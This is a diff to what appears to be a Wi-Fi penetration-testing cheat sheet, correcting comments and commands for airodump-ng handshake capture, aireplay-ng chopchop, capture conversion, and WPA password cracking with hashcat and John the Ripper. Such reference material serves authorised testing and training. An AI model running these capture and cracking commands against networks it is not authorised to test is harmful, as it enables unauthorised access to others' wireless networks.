@@ -129,7 +129,7 @@ hashcat -m 22000 pmkid.hc22000 wordlist.txt
 
 **Airodump-ng Advanced Options**
 ```bash
-# Save only handshakes in pcap format
+# Write only the pcap output (all captured frames, not just handshakes; skips csv/kismet files)
 sudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture --output-format pcap wlan1mon
 
 # Show hardware manufacturers
@@ -161,7 +161,7 @@ sudo aireplay-ng --chopchop -b AA:BB:CC:DD:EE:FF -h YOUR:MAC wlan1mon
 
 **Converting Capture Files**
 ```bash
-# Convert .cap to pcapng (required for hcxpcapngtool input)
+# Optional: convert .cap to pcapng (hcxpcapngtool also reads .cap/.pcap directly)
 editcap -F pcapng capture-01.cap capture-01.pcapng
 
 # Convert pcapng to Hashcat unified format (mode 22000)
@@ -186,7 +186,8 @@ hashcat -m 22000 output.hc22000 wordlist.txt -r rules/best64.rule
 
 **Cracking with John the Ripper**
 ```bash
-hccap2john capture.hccap > hash.txt
+# hccap is a legacy format; extract directly from the capture with wpapcap2john (John jumbo)
+wpapcap2john capture-01.cap > hash.txt
 john --wordlist=wordlist.txt hash.txt
 ```
 
